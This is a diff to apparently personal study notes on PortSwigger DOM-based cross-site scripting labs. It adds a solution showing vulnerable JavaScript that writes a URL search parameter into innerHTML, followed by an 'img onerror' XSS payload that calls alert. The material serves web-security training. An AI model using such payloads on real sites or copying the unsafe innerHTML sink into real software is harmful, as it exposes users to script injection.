@@ -47,7 +47,7 @@ viewed.***
 
 </details>
 
-## dom-based
+## [dom-based](https://portswigger.net/web-security/cross-site-scripting/dom-based#exploiting-dom-xss-with-different-sources-and-sinks)
 
 <details>
 <summary>
@@ -155,5 +155,23 @@ viewed.***
 </summary>
 
 ***This lab contains a [DOM-based cross-site scripting](https://portswigger.net/web-security/cross-site-scripting/dom-based) vulnerability in the search blog functionality. It uses an `innerHTML` assignment, which changes the HTML contents of a `div` element, using data from `location.search`.<br> To solve this lab, perform a cross-site scripting attack that calls the `alert` function.***
+
+- Solution
+
+    1. Use the search functionality and search for *script* tags using the *debugger*. 
+    2. Vulnerable JavaScript.
+        ```js
+            function doSearchQuery(query) {
+            document.getElementById('searchMessage').innerHTML = query;
+        }
+        var query = (new URLSearchParams(window.location.search)).get('search');
+        if(query) {
+            doSearchQuery(query);
+        }
+        ```
+    3. XSS payload.
+        ```html
+        /?search=<img src=1337 onerror=alert(1)>
+        ```
 
 </details>
